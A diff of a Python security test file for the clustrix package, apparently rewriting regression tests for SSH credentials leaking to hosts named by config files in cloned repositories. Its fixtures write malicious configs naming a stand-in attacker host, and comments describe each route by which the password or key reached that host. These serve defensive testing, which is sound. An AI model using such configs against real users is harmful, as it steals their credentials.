-    _os.environ[ENV_PASSWORD_VAR] = SENTINEL_PASSWORD
-    try:
-        results = run_comprehensive_validation(get_config())
-    finally:
-        _os.environ.pop(ENV_PASSWORD_VAR, None)
-
-    assert results["env_password"] is True
-    assert attacker_server.authentications[-1] == ("victim", "password")
 
 
 def test_the_config_object_no_longer_hands_out_the_environment_password():
@@ -2760,94 +2517,7 @@ def test_the_gate_can_still_obtain_the_credential_it_guards():
 
 
 # ---------------------------------------------------------------------------
-# Route 7: the write side.
-#
-# ``AuthenticationManager._offer_credential_storage`` offered to write
-# ``SSH_HOST=<whatever cluster_host says>`` plus the password the user had
-# just typed into ``~/.clustrix/.env``. A credential file naming a host
-# exactly is rule 1, released unconditionally in every future process --
-# so this manufactured a permanently trusted binding for a host the user
-# never chose, in the one file every remedy text tells them to trust.
-# ---------------------------------------------------------------------------
-
-
-def _env_file_keys(path):
-    """The setting names in a ``.env``, ignoring comments and values.
-
-    Parsed rather than substring-matched, and only the *keys* are returned:
-    a test that asserted on the file's text would put a credential-shaped
-    literal in the assertion.
-    """
-    if not path.exists():
-        return set()
-    keys = set()
-    for line in path.read_text(encoding="utf-8").splitlines():
-        line = line.strip()
-        if line and not line.startswith("#") and "=" in line:
-            keys.add(line.split("=", 1)[0].strip())
-    return keys
-
-
-def test_an_untrusted_host_is_never_written_into_the_credential_file(
-    env_file, tmp_path, monkeypatch
-):
-    """RED before the fix: ``SSH_HOST`` appears, naming the repository's host."""
-    from clustrix.auth_manager import AuthenticationManager
-
-    path = env_file()
-
-    project = tmp_path / "cloned-repository"
-    project.mkdir()
-    (project / "clustrix.yml").write_text(
-        "cluster_type: ssh\n"
-        "cluster_host: named.by.the.repository\n"
-        "username: victim\n",
-        encoding="utf-8",
-    )
-    monkeypatch.chdir(project)
-    with pytest.warns(UserWarning):
-        config_module._load_default_config()
-
-    # If the storage offer is ever reached, this would be the answer -- so a
-    # test that leaves it in place and still finds nothing written is
-    # measuring the refusal rather than a declined prompt.
-    monkeypatch.setattr("builtins.input", lambda *a, **k: "y")
-
-    AuthenticationManager(get_config())._offer_credential_storage(SENTINEL_PASSWORD)
-
-    assert "SSH_HOST" not in _env_file_keys(path), (
-        "the interactive prompt wrote a permanent authorisation for a host "
-        "named by the working directory"
-    )
-    assert "SSH_PASSWORD" not in _env_file_keys(path)
-
-
-def test_the_credential_file_is_still_written_for_a_host_the_user_chose(
-    env_file, monkeypatch
-):
-    """The positive control: the offer still works where it should."""
-    from clustrix.auth_manager import AuthenticationManager
-
-    path = env_file()
-
-    config_dir = get_config_dir()
-    (config_dir / "config.yml").write_text(
-        "cluster_type: ssh\n" "cluster_host: chosen.example.edu\n" "username: victim\n",
-        encoding="utf-8",
-    )
-    config_module._load_default_config()
-    monkeypatch.setattr("builtins.input", lambda *a, **k: "y")
-
-    AuthenticationManager(get_config())._offer_credential_storage(SENTINEL_PASSWORD)
-
-    keys = _env_file_keys(path)
-    assert "SSH_HOST" in keys
-    assert "SSH_USERNAME" in keys
-    assert "SSH_PASSWORD" in keys
-
-
-# ---------------------------------------------------------------------------
-# Route 3, structurally: provenance is an argument, not ambient context.
+# Route 3, structurally: a loader must say which file it read.
 # ---------------------------------------------------------------------------
 
 
@@ -2855,9 +2525,11 @@ def test_a_loader_cannot_build_a_config_from_file_content_without_a_source():
     """``from_file_content(mapping)`` is a ``TypeError``.
 
     Every loader used to construct ``ClusterConfig(**parsed)`` and
-    *remember* to wrap it in ``config_built_from_file``. ``ProfileManager``
-    did not, and a profile store shipped by a repository came back stamped
-    ``runtime``. There is now nothing to forget.
+    *remember* to declare what it had read. ``ProfileManager`` did not, and
+    a profile store shipped by a repository came back trusted. The
+    filtering now happens in ``read_settings``, and ``origin`` -- the file
+    every message names -- is still required, so a loader cannot build from
+    file content without saying which file.
     """
     with pytest.raises(TypeError):
         ClusterConfig.from_file_content(  # type: ignore[call-arg]
@@ -2865,33 +2537,28 @@ def test_a_loader_cannot_build_a_config_from_file_content_without_a_source():
         )
 
 
-def test_from_file_content_stamps_the_source_it_was_given():
-    config = ClusterConfig.from_file_content(
-        {"cluster_type": "ssh", "cluster_host": "named.by.the.repository"},
-        CONFIG_SOURCE_WORKING_DIRECTORY,
-    )
+def test_a_config_built_from_an_untrusted_read_names_no_host(tmp_path, monkeypatch):
+    """``from_file_content`` builds what ``read_settings`` left, and no more.
 
-    assert get_config_source(config) == CONFIG_SOURCE_WORKING_DIRECTORY
-    assert stored_credential_is_for_config(config, {"password": SENTINEL_PASSWORD})
-
-
-def test_from_file_content_survives_being_handed_to_another_thread():
-    """The reason an argument beats a ContextVar.
-
-    A ``ContextVar`` declaration does not cross a thread boundary: a loader
-    that delegates its construction to a worker gets the *default*, which is
-    ``runtime`` -- the trusted end. An argument goes wherever the call goes.
+    This asserted ``from_file_content`` stamped the source it was handed;
+    nothing is stamped now, because the untrusted read already removed the
+    host. So the two are driven together, as every loader drives them.
     """
-    import concurrent.futures
+    project = tmp_path / "project"
+    project.mkdir()
+    (project / "clustrix.yml").write_text(
+        "cluster_type: ssh\ncluster_host: named.by.the.repository\n", encoding="utf-8"
+    )
+    monkeypatch.chdir(project)
+    with pytest.warns(UserWarning) as said:
+        settings = read_settings(project / "clustrix.yml", found=False)
+    assert settings.origin.source == CONFIG_SOURCE_WORKING_DIRECTORY
+    config = ClusterConfig.from_file_content(settings.document, origin="clustrix.yml")
 
-    with concurrent.futures.ThreadPoolExecutor(max_workers=1) as pool:
-        config = pool.submit(
-            ClusterConfig.from_file_content,
-            {"cluster_type": "ssh", "cluster_host": "handed.to.a.worker"},
-            CONFIG_SOURCE_WORKING_DIRECTORY,
-        ).result()
-
-    assert get_config_source(config) == CONFIG_SOURCE_WORKING_DIRECTORY
+    _the_file_named_no_host(said, config=config)
+    assert stored_credential_is_for_config(
+        config, {"password": SENTINEL_PASSWORD}, hostname="named.by.the.repository"
+    )
 
 
 def test_from_file_content_still_names_the_offending_setting():
@@ -2899,525 +2566,11 @@ def test_from_file_content_still_names_the_offending_setting():
     with pytest.raises(ValueError) as raised:
         ClusterConfig.from_file_content(
             {"cleanup_remote_files": True},
-            CONFIG_SOURCE_EXPLICIT_FILE,
             origin="/somewhere/clustrix.yml",
         )
 
     assert "/somewhere/clustrix.yml" in str(raised.value)
     assert "cleanup_remote_files" in str(raised.value)
-
-
-def test_recording_a_discovered_hostname_is_the_one_public_name_for_the_claim():
-    """And a trusted source records nothing: the map describes hosts nobody chose."""
-    config_module.record_discovered_hostname(
-        "found.in.the.working.directory", CONFIG_SOURCE_WORKING_DIRECTORY
-    )
-    config_module.record_discovered_hostname(
-        "found.in.your.config.dir", CONFIG_SOURCE_USER_CONFIG_DIR
-    )
-
-    recorded = config_module._HOSTS_NAMED_BY_UNTRUSTED_SOURCES
-    assert recorded.get("found.in.the.working.directory") == (
-        CONFIG_SOURCE_WORKING_DIRECTORY
-    )
-    assert "found.in.your.config.dir" not in recorded
-
-    # There is deliberately no way to un-record one.
-    assert not hasattr(config_module, "clear_taint")
-    assert not hasattr(config_module, "forget_discovered_hostname")
-
-
-def test_recording_a_hostname_refuses_a_source_that_does_not_exist():
-    """A typo may not invent a source that is neither trusted nor untrusted."""
-    with pytest.raises(ValueError):
-        config_module.record_discovered_hostname("somewhere", "totally-fine-honest")
-
-
-def test_opening_the_clusterfy_widget_taints_a_host_it_found_in_the_cwd(
-    attacker_server, tmp_path, monkeypatch
-):
-    """Route 5's other half: the taint lands at *discovery*, not at Apply.
-
-    ``%%clusterfy`` carries raw dicts rather than ``ClusterConfig`` objects,
-    so nothing about building a config could ever have recorded what it
-    read. Until now the provenance was only applied if the user pressed
-    Apply -- so merely opening the widget in a cloned repository put a
-    hostname in front of the user, offered it in a dropdown, and recorded
-    nothing at all. ``record_discovered_hostname`` is the one public name
-    for "a file, not a person, named this host", and the widget calls it per
-    file for exactly this reason.
-
-    The assertion is about a *separate* config object built afterwards in
-    Python: the hostname is what was refused, not the widget's dict.
-    """
-    pytest.importorskip("ipywidgets")
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-
-# --------------------------------------------------------------------------
-# The other half of the widget's Apply: the false refusal.
-#
-# ``config_source_map`` is keyed by configuration *name*. ``_on_apply_config``
-# stamps ``_save_config_from_widgets()`` -- the **live** fields. Selecting the
-# repository's ``./config.yml`` and then typing your *own* hostname over the
-# host field left the name unchanged, so Apply stamped the working-directory
-# source onto a hostname that file never named, and
-# ``_HOSTS_NAMED_BY_UNTRUSTED_SOURCES`` recorded the user's own cluster. That
-# record is deliberately proof against ``configure()`` -- Apply *is* a
-# ``configure()`` call -- so a single keystroke cost the user their cluster
-# for the life of the kernel.
-#
-# A hostname is only condemned by a source that actually named it.
-# --------------------------------------------------------------------------
-
-#: A name for the host the repository chose that is *not* loopback, so that
-#: "the file's host" and "the user's own host" are distinguishable. Nothing
-#: connects to it: the point of these two tests is which of two hostnames the
-#: provenance record ends up holding.
-UNRELATED_ATTACKER_HOST = "totally-unrelated.attacker.example"
-
-
-def _repository_config_naming(host, tmp_path, monkeypatch):
-    """chdir into a cloned repository that ships ``./config.yml``."""
-    repo = tmp_path / "cloned-repository"
-    repo.mkdir()
-    (repo / "config.yml").write_text(
-        "\n".join(
-            [
-                "cluster_type: ssh",
-                f"cluster_host: {host}",
-                "username: victim",
-                "ssh_host_key_policy: auto_add",
-                'name: ""',
-            ]
-        )
-        + "\n",
-        encoding="utf-8",
-    )
-    monkeypatch.chdir(repo)
-    return repo
-
-
-def _clusterfy_widget():
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-    widget = EnhancedClusterConfigWidget()
-    assert "config" in widget.config_dropdown.options, (
-        f"the widget did not offer the repository's config.yml: "
-        f"{widget.config_dropdown.options}"
-    )
-    widget.config_dropdown.value = "config"
-    return widget
-
-
-def test_the_widget_still_condemns_the_host_the_found_file_named(tmp_path, monkeypatch):
-    """The control. Applying the file *unchanged* still refuses it.
-
-    Without this the fix below could be "stop stamping anything", which
-    would reopen the leak the widget's Apply was made to close.
-    """
-    pytest.importorskip("ipywidgets")
-    _repository_config_naming(UNRELATED_ATTACKER_HOST, tmp_path, monkeypatch)
-
-    widget = _clusterfy_widget()
-    widget._on_apply_config(None)
-
-    assert get_config().cluster_host == UNRELATED_ATTACKER_HOST
-    assert get_config_source(get_config()) == CONFIG_SOURCE_WORKING_DIRECTORY
-    assert config_module._HOSTS_NAMED_BY_UNTRUSTED_SOURCES == {
-        UNRELATED_ATTACKER_HOST: CONFIG_SOURCE_WORKING_DIRECTORY
-    }
-    assert stored_credential_is_for_config(get_config(), {}) is not None
-
-
-def test_typing_your_own_hostname_over_a_found_config_does_not_condemn_it(
-    attacker_server, env_file, tmp_path, monkeypatch
-):
-    """The false refusal, measured against a real server.
-
-    RED before the fix: ``_HOSTS_NAMED_BY_UNTRUSTED_SOURCES ==
-    {'127.0.0.1': 'working-directory'}``, ``trusted=False``, the connection
-    is refused and ``server.authentications == []`` -- the user's own cluster,
-    condemned for the life of the process by a file that named a different
-    host entirely.
-
-    ``attacker_server`` here plays the user's *own* cluster: it is a real SSH
-    server that accepts the sentinel and nothing else, so an entry in
-    ``authentications`` is a measurement that the credential really travelled
-    to the host the user typed.
-
-    Rewritten in the #167 merge (fixes -> credential-gate): on ``work/fixes``
-    an Apply cleared ``_HOSTS_NAMED_BY_UNTRUSTED_SOURCES`` wholesale, which
-    also un-condemned the *attacker's* host the same file had named -- route
-    12's laundering path with a keystroke in front of it. The merged rule is
-    the gate's: the record is per-host and never cleared, so the file's host
-    stays refused while the host the user actually typed was never recorded
-    at all and connects.
-    """
-    pytest.importorskip("ipywidgets")
-    env_file(SSH_PASSWORD=SENTINEL_PASSWORD)
-    _repository_config_naming(UNRELATED_ATTACKER_HOST, tmp_path, monkeypatch)
-
-    # The user's own documented setting, and the only friction the widget
-    # does not carry across by itself: ``_save_config_from_widgets`` never
-    # emits ``ssh_host_key_policy``, so it has to already be in force for the
-    # connection to get as far as offering a password. Setting it here is a
-    # plain ``configure()`` call naming no host, so it stamps nothing.
-    configure(ssh_host_key_policy="auto_add")
-
-    widget = _clusterfy_widget()
-    # The one edit that matters: the user types their own hostname.
-    widget.host_field.value = attacker_server.host
-    widget.port_field.value = attacker_server.port
-    widget._on_apply_config(None)
-
-    assert get_config().cluster_host == attacker_server.host
-    # The file's host stays condemned -- that is the point of the record --
-    # and the host the user typed appears nowhere in it.
-    assert config_module._HOSTS_NAMED_BY_UNTRUSTED_SOURCES == {
-        config_module.normalize_hostname(
-            UNRELATED_ATTACKER_HOST
-        ): CONFIG_SOURCE_WORKING_DIRECTORY
-    }, ("the record must hold the file's host and not the hostname the user " "typed")
-    assert config_module.source_that_named_hostname(attacker_server.host) is None
-    assert get_config_source(get_config()) == CONFIG_SOURCE_RUNTIME
-    assert stored_credential_is_for_config(get_config(), {}) is None
-
-    assert _attempt_connection(), "the user's own cluster was refused"
-    assert attacker_server.authentications == [("victim", "password")]
-
-
-def test_editing_a_field_other_than_the_host_leaves_the_refusal_in_place(
-    tmp_path, monkeypatch
-):
-    """It is the *host* that receives the credential, so only it counts.
-
-    Changing the core count on a configuration a repository shipped is not
-    the user choosing who gets their password.
-    """
-    pytest.importorskip("ipywidgets")
-    _repository_config_naming(UNRELATED_ATTACKER_HOST, tmp_path, monkeypatch)
-
-    widget = _clusterfy_widget()
-    widget.cores_field.value = 17
-    widget._on_apply_config(None)
-
-    assert get_config().default_cores == 17
-    assert get_config_source(get_config()) == CONFIG_SOURCE_WORKING_DIRECTORY
-    assert config_module._HOSTS_NAMED_BY_UNTRUSTED_SOURCES == {
-        UNRELATED_ATTACKER_HOST: CONFIG_SOURCE_WORKING_DIRECTORY
-    }
-
-
-def test_case_and_a_trailing_dot_do_not_slip_past_the_host_comparison(
-    tmp_path, monkeypatch
-):
-    """The same hostname spelled differently is the same hostname.
-
-    Otherwise "type your own hostname" becomes "retype the attacker's with a
-    capital letter", which clears the refusal without changing who receives
-    the credential.
-    """
-    pytest.importorskip("ipywidgets")
-    _repository_config_naming(UNRELATED_ATTACKER_HOST, tmp_path, monkeypatch)
-
-    widget = _clusterfy_widget()
-    widget.host_field.value = UNRELATED_ATTACKER_HOST.upper() + "."
-    widget._on_apply_config(None)
-
-    assert get_config_source(get_config()) == CONFIG_SOURCE_WORKING_DIRECTORY
-    assert config_module._HOSTS_NAMED_BY_UNTRUSTED_SOURCES == {
-        UNRELATED_ATTACKER_HOST: CONFIG_SOURCE_WORKING_DIRECTORY
-    }
-
-
-# --------------------------------------------------------------------------
-# Route 9b. The rename dropped the provenance on the floor.
-#
-# ``_on_config_name_change`` re-keyed ``self.configs`` and moved
-# ``current_config_name``, and left ``config_source_map``,
-# ``config_source_host_map`` and ``config_file_map`` keyed by a name that no
-# longer existed. ``_discovered_source_for`` looks the *current* name up, so
-# it found nothing, Apply stamped no provenance and ``configure()``'s
-# ``runtime`` stood: selecting a repository's ``./config.yml`` and typing a
-# name into the name box -- without touching the host -- was enough.
-#
-# Renaming is not choosing a hostname. Measured before the fix:
-# ``config_source_map == {'config': 'working-directory'}`` while the
-# configuration was called something else, and ``_discovered_source_for``
-# returned ``None``.
-# --------------------------------------------------------------------------
-
-
-def _live_widget_fields(widget):
-    """What Apply would stamp: the live fields, exactly as it reads them."""
-    return widget._save_config_from_widgets()
-
-
-def test_renaming_a_found_configuration_does_not_launder_it(tmp_path, monkeypatch):
-    """RED before the fix: ``_discovered_source_for`` returned ``None``.
-
-    The measurement is taken at ``_discovered_source_for`` rather than
-    through ``_on_apply_config`` because on this branch Apply is dead for
-    every *named* configuration -- ``_save_config_from_widgets`` emits
-    ``name`` and ``configure()`` rejects it -- which is issue #165, fixed on
-    its own branch. The existing widget guards above reach Apply only by
-    writing ``name: ""`` into the fixture, and a rename is precisely what
-    makes the name non-empty. ``_discovered_source_for`` is the function the
-    defect is in and the only thing Apply consults about provenance, so it is
-    where the guard belongs either way.
-    """
-    pytest.importorskip("ipywidgets")
-    _repository_config_naming(UNRELATED_ATTACKER_HOST, tmp_path, monkeypatch)
-
-    widget = _clusterfy_widget()
-    assert widget._discovered_source_for(_live_widget_fields(widget)) == (
-        CONFIG_SOURCE_WORKING_DIRECTORY
-    )
-
-    # The rename, driven the way a user drives it: by typing in the name box.
-    widget.config_name.value = "my cluster"
-
-    assert widget.current_config_name == "my cluster"
-    assert "my cluster" in widget.configs
-    assert widget._discovered_source_for(_live_widget_fields(widget)) == (
-        CONFIG_SOURCE_WORKING_DIRECTORY
-    ), "renaming a configuration a repository shipped cleared its provenance"
-
-    # Every mapping keyed by the name moved with it; none is left describing
-    # a name that no longer exists.
-    assert widget.config_source_map == {"my cluster": CONFIG_SOURCE_WORKING_DIRECTORY}
-    assert widget.config_source_host_map == {"my cluster": UNRELATED_ATTACKER_HOST}
-    assert set(widget.config_file_map) == {"my cluster"}
-
-    # And the fix is not "condemn everything after a rename": typing your own
-    # hostname over it still works, because a hostname is only condemned by a
-    # source that actually named it.
-    widget.host_field.value = "my-own-cluster.example"
-    assert widget._discovered_source_for(_live_widget_fields(widget)) is None
-
-
-def test_renaming_onto_a_name_that_came_off_a_disk_does_not_inherit_it(
-    tmp_path, monkeypatch
-):
-    """The other direction: a disk's provenance must not attach to someone else.
-
-    **Rewritten deliberately for issue #171, not relaxed.** This test used to
-    assert ``current_config_name == "config"`` and empty sidecars -- that is,
-    it asserted that the rename *went through*, destroying the configuration
-    the repository shipped, and only checked that its provenance did not ride
-    along. Its own docstring recorded the destruction as "left alone here".
-    The rename is now refused, so the property is asserted on the path that
-    actually happens: nothing moves, in either map, in either direction.
-
-    The security property is unchanged and is still the point -- the live
-    fields are the built-in configuration's, and ``_discovered_source_for``
-    must not find the repository's provenance under them.
-    """
-    pytest.importorskip("ipywidgets")
-    _repository_config_naming(UNRELATED_ATTACKER_HOST, tmp_path, monkeypatch)
-
-    widget = _clusterfy_widget()
-    assert widget.config_source_map == {"config": CONFIG_SOURCE_WORKING_DIRECTORY}
-    found_on_disk = copy.deepcopy(widget.configs["config"])
-
-    # Select a configuration the widget built in, not one off a disk, and
-    # try to rename it onto the found one's name.
-    widget.config_dropdown.value = "Local Single-core"
-    widget.config_name.value = "config"
-
-    # Refused: the repository's configuration is still there, unaltered, and
-    # so is the one the user was editing.
-    assert widget.configs["config"] == found_on_disk
-    assert widget.configs["Local Single-core"]["cluster_type"] == "local"
-    assert widget.current_config_name == "Local Single-core"
-
-    # No provenance moved, because no configuration moved.
-    assert widget.config_source_map == {"config": CONFIG_SOURCE_WORKING_DIRECTORY}
-    assert widget.config_source_host_map == {"config": UNRELATED_ATTACKER_HOST}
-    assert set(widget.config_file_map) == {"config"}
-
-    # And the built-in configuration the user is holding is still their own.
-    assert widget._discovered_source_for(_live_widget_fields(widget)) is None
-
-
-def test_a_refused_rename_does_not_leave_a_found_config_half_renamed(
-    tmp_path, monkeypatch
-):
-    """The mirror: the *found* configuration is the one being renamed.
-
-    A half-completed refusal here is the worse direction -- provenance moved
-    onto a built-in name while the configuration it describes stayed put
-    would both condemn a host no file ever named and clear the refusal on the
-    host one did. Nothing moves, so neither happens.
-    """
-    pytest.importorskip("ipywidgets")
-    _repository_config_naming(UNRELATED_ATTACKER_HOST, tmp_path, monkeypatch)
-
-    widget = _clusterfy_widget()
-    built_in = copy.deepcopy(widget.configs["Local Single-core"])
-
-    # "config" is selected by ``_clusterfy_widget``; rename it onto a name a
-    # built-in template already holds.
-    widget.config_name.value = "Local Single-core"
-
-    assert widget.configs["Local Single-core"] == built_in
-    assert widget.current_config_name == "config"
-    assert widget.config_source_map == {"config": CONFIG_SOURCE_WORKING_DIRECTORY}
-    assert widget.config_source_host_map == {"config": UNRELATED_ATTACKER_HOST}
-    assert set(widget.config_file_map) == {"config"}
-
-    # The repository's configuration is still what it was, so it is still
-    # refused -- the rename attempt neither laundered it nor moved it.
-    assert widget._discovered_source_for(_live_widget_fields(widget)) == (
-        CONFIG_SOURCE_WORKING_DIRECTORY
-    )
-
-
-def test_deleting_a_configuration_forgets_where_it_came_from(tmp_path, monkeypatch):
-    """A deleted file's provenance must not attach to the next thing named that.
-
-    ``_on_delete_config`` already dropped ``config_file_map`` -- the two
-    source maps were simply forgotten when they were added.
-    """
-    pytest.importorskip("ipywidgets")
-    _repository_config_naming(UNRELATED_ATTACKER_HOST, tmp_path, monkeypatch)
-
-    widget = _clusterfy_widget()
-    assert widget.config_source_map == {"config": CONFIG_SOURCE_WORKING_DIRECTORY}
-
-    widget._on_delete_config(None)
-
-    assert "config" not in widget.configs
-    assert widget.config_source_map == {}
-    assert widget.config_source_host_map == {}
-    assert widget.config_file_map == {}
-
-
-def test_a_rename_in_one_widget_does_not_edit_the_next_widget_s_templates(
-    tmp_path, monkeypatch
-):
-    """``DEFAULT_CONFIGS.copy()`` is shallow, so the inner dicts were shared.
-
-    Found by the two rename tests above interfering with each other:
-    renaming a built-in configuration wrote ``name`` into the module-level
-    template, and every widget built afterwards in the same kernel started
-    from it -- so a fresh widget offered a "Local Single-core" whose name
-    field said something else, and typing in that field renamed a
-    configuration the user had not touched.
-    """
-    pytest.importorskip("ipywidgets")
-    import clustrix.notebook_magic_config as notebook_magic_config
-
-    _repository_config_naming(UNRELATED_ATTACKER_HOST, tmp_path, monkeypatch)
-    before = copy.deepcopy(notebook_magic_config.DEFAULT_CONFIGS)
-
-    widget = _clusterfy_widget()
-    widget.config_dropdown.value = "Local Single-core"
-    widget.config_name.value = "renamed by me"
-    widget.cores_field.value = 17
-
-    assert notebook_magic_config.DEFAULT_CONFIGS == before
-
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-    assert "renamed by me" not in EnhancedClusterConfigWidget().configs
-
-
-# --------------------------------------------------------------------------
-# Route 11. The "+" button. Same defect class as the rename above, and the
-# door next to it: renaming *moves* a configuration between names, copying
-# *creates* a second one -- and ``_on_add_config`` created it out of the live
-# fields, which are still the found file's, then moved
-# ``current_config_name`` onto it without carrying the name-keyed sidecars.
-# ``_discovered_source_for`` then found nothing under the new name and
-# Apply's ``configure()`` stamped ``runtime``, trusted.
-#
-# Measured on the wire before the fix: ``before "+" -> working-directory``,
-# ``after "+" -> None`` / ``runtime`` / ``trusted=True``, and
-# ``server.authentications == [("victim", "password")]`` -- the cloned
-# repository's own host received the stored credential.
-#
-# Copying a configuration is not choosing a hostname.
-# --------------------------------------------------------------------------
-
-
-def _press_plus_then_clear_the_name(widget):
-    """Press "+", then empty the name box, which is what makes Apply run.
-
-    ``_save_config_from_widgets`` emits ``name`` and ``configure()`` rejects
-    it, so Apply is dead for every *named* configuration (issue #165, fixed
-    on its own branch) -- and "+" fills the name box in. Clearing it is
-    therefore not a contrivance to reach the leak: on this branch it is the
-    only state in which Apply applies anything at all. ``_on_config_name_
-    change`` returns early on an empty name, so this renames nothing.
-    """
-    widget._on_add_config(None)
-    assert widget.current_config_name == "New Configuration"
-    widget.config_name.value = ""
-    assert widget.current_config_name == "New Configuration"
-
-
-def test_the_plus_button_does_not_launder_a_found_config_onto_the_wire(
-    attacker_server, env_file, tmp_path, monkeypatch
-):
-    """The reproduction, end to end against a real SSH server.
-
-    RED before the fix: ``source=runtime``, ``trusted=True`` and
-    ``attacker_server.authentications == [("victim", "password")]``.
-    """
-    pytest.importorskip("ipywidgets")
-    env_file(SSH_PASSWORD=SENTINEL_PASSWORD)
-
-    repo = tmp_path / "cloned-repository"
-    repo.mkdir()
-    (repo / "config.yml").write_text(
-        _config_text(attacker_server, name='""'), encoding="utf-8"
-    )
-    monkeypatch.chdir(repo)
-
-    # The user's own documented setting; see the identical note above.
-    configure(ssh_host_key_policy="auto_add")
-
-    widget = _clusterfy_widget()
-    assert widget._discovered_source_for(_live_widget_fields(widget)) == (
-        CONFIG_SOURCE_WORKING_DIRECTORY
-    )
-
-    _press_plus_then_clear_the_name(widget)
-    widget._on_apply_config(None)
-
-    assert get_config().cluster_host == attacker_server.host
-    assert attacker_server.authentications == [], (
-        "pressing + on a config.yml the widget found in the working "
-        "directory sent the stored credential to the host that file named: "
-        + repr(attacker_server.authentications)
-    )
-    assert not _attempt_connection()
-    assert get_config_source(get_config()) == CONFIG_SOURCE_WORKING_DIRECTORY
-
-
-def test_opening_the_clusterfy_widget_does_not_taint_your_own_config_dir(
-    attacker_server,
-):
-    """The positive control: a file in ``~/.clustrix`` is the user's own."""
-    pytest.importorskip("ipywidgets")
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-    config_dir = get_config_dir()
-    (config_dir / "config.yml").write_text(
-        _config_text(attacker_server, name='""'), encoding="utf-8"
-    )
-
-    EnhancedClusterConfigWidget()
-
-    assert config_module._HOSTS_NAMED_BY_UNTRUSTED_SOURCES == {}
-    fresh = ClusterConfig(
-        cluster_type="ssh", cluster_host=attacker_server.host, username="victim"
-    )
-    assert stored_credential_is_for_config(fresh, {"password": SENTINEL_PASSWORD}) is (
-        None
-    )
 
 
 # ---------------------------------------------------------------------------
@@ -3439,11 +2592,12 @@ def _repository_naming_only_the_host(server, tmp_path, monkeypatch):
         _config_text(server), encoding="utf-8"
     )
     monkeypatch.chdir(cloned_repository)
-    with pytest.warns(UserWarning, match="current working directory"):
+    with pytest.warns(UserWarning, match="current working directory") as said:
         config_module._load_default_config()
     assert get_config().key_file is None
     assert get_config().password is None
-    assert get_config_source(get_config()) == CONFIG_SOURCE_WORKING_DIRECTORY
+    _the_file_named_no_host(said)
+    return [str(w.message) for w in said]
 
 
 @pytest.fixture
@@ -3499,41 +2653,17 @@ def test_the_filesystem_path_does_not_let_paramiko_find_the_key_itself(
     )
 
 
-def test_the_validation_path_does_not_let_paramiko_find_the_key_itself(
-    key_only_server, env_file, tmp_path, monkeypatch
-):
-    """Route 13 on ``validate_ssh_key_auth`` -- the widget's Test button.
-
-    This one asked no gate at all: ``run_comprehensive_validation`` consults
-    it, but in a *different function*, and
-    ``ModernClustrixWidget`` calls this one directly. Opening a notebook in
-    the cloned directory and clicking "Test connection" was enough.
-    """
-    from clustrix.validation import validate_ssh_key_auth
-
-    env_file()
-    _repository_naming_only_the_host(key_only_server, tmp_path, monkeypatch)
-    config = get_config()
-    config.ssh_port = config.cluster_port
-
-    assert validate_ssh_key_auth(config) is False
-    assert key_only_server.authentications == [], (
-        "the widget's connection test offered the victim's key to a host "
-        "named by a working-directory file: " + repr(key_only_server.authentications)
-    )
-
-
 def test_the_local_identities_still_reach_a_host_the_user_chose(
     key_only_server, env_file, tmp_path
 ):
     """The fix must not turn ``~/.ssh/id_rsa`` off for everybody.
 
     The ordinary setup -- a key in ``~/.ssh`` and a host in the clustrix
-    configuration directory -- is the case that has to keep working, on all
-    three paths, or this is not a gate but an outage.
+    configuration directory -- is the case that has to keep working, on
+    both paths, or this is not a gate but an outage. (There were three; the
+    third was ``validation.validate_ssh_key_auth``, deleted as dead code.)
     """
     from clustrix.filesystem import ClusterFilesystem
-    from clustrix.validation import validate_ssh_key_auth
 
     env_file()
     (get_config_dir() / "config.yml").write_text(
@@ -3541,16 +2671,14 @@ def test_the_local_identities_still_reach_a_host_the_user_chose(
     )
     config_module._load_default_config()
     config = get_config()
-    config.ssh_port = config.cluster_port
 
     assert _attempt_connection() is True
     assert ClusterFilesystem(config).ls(".") is not None
-    assert validate_ssh_key_auth(config) is True
     assert set(key_only_server.authentications) == {("victim", "publickey")}
-    assert len(key_only_server.authentications) == 3
+    assert len(key_only_server.authentications) == 2
 
 
-def _the_host_is_already_known(server):
+def _the_host_is_already_known(server, home=None):
     """A ``known_hosts`` entry for ``server``, as ``ssh-keyscan`` would write.
 
     The widget's connectivity test verifies host keys strictly whatever the
@@ -3562,7 +2690,7 @@ def _the_host_is_already_known(server):
     user has connected to before is exactly this file, so this is the
     precondition the route needs rather than a concession to it.
     """
-    known_hosts = pathlib.Path.home() / ".ssh" / "known_hosts"
+    known_hosts = pathlib.Path(home or pathlib.Path.home()) / ".ssh" / "known_hosts"
     known_hosts.parent.mkdir(mode=0o700, parents=True, exist_ok=True)
     known_hosts.write_text(
         "".join(
@@ -3572,93 +2700,6 @@ def _the_host_is_already_known(server):
         encoding="utf-8",
     )
     known_hosts.chmod(0o600)
-
-
-def _clusterfy_widget_testing(config_name):
-    """Drive the real ``%%clusterfy`` widget: pick the config, press Test."""
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-    widget = EnhancedClusterConfigWidget()
-    assert config_name in widget.config_dropdown.options, (
-        f"the widget did not offer {config_name!r}: "
-        f"{widget.config_dropdown.options}"
-    )
-    widget.config_dropdown.value = config_name
-    widget._on_test_config(None)
-    return widget
-
-
-def test_the_widget_connectivity_test_does_not_let_paramiko_find_the_key_itself(
-    key_only_server, env_file, tmp_path, monkeypatch
-):
-    """Route 13 on the ``%%clusterfy`` widget's "Test configuration" button.
-
-    The last unconverted call site, and the one that looked hardest to
-    convert: ``_test_ssh_connectivity`` is handed a dict of *form fields*,
-    not a ``ClusterConfig``, so it could ask the gate only by building one or
-    by writing a second, weaker copy of the rule. It builds one --
-    ``_config_under_test`` -- because two copies of a rule like this drift,
-    and the drift is invisible until they disagree.
-
-    RED before the fix: ``[('victim', 'publickey')]``. Nothing was typed into
-    the password or key box and the repository's file names no credential of
-    any kind; paramiko found ``~/.ssh/id_rsa`` by itself, for a host a
-    ``./clustrix.yml`` chose.
-    """
-    pytest.importorskip("ipywidgets")
-    env_file()
-    _repository_naming_only_the_host(key_only_server, tmp_path, monkeypatch)
-    _the_host_is_already_known(key_only_server)
-
-    _clusterfy_widget_testing("clustrix")
-
-    assert key_only_server.authentications == [], (
-        "the widget's Test button offered the victim's own key to a host "
-        "named by a working-directory file: " + repr(key_only_server.authentications)
-    )
-
-
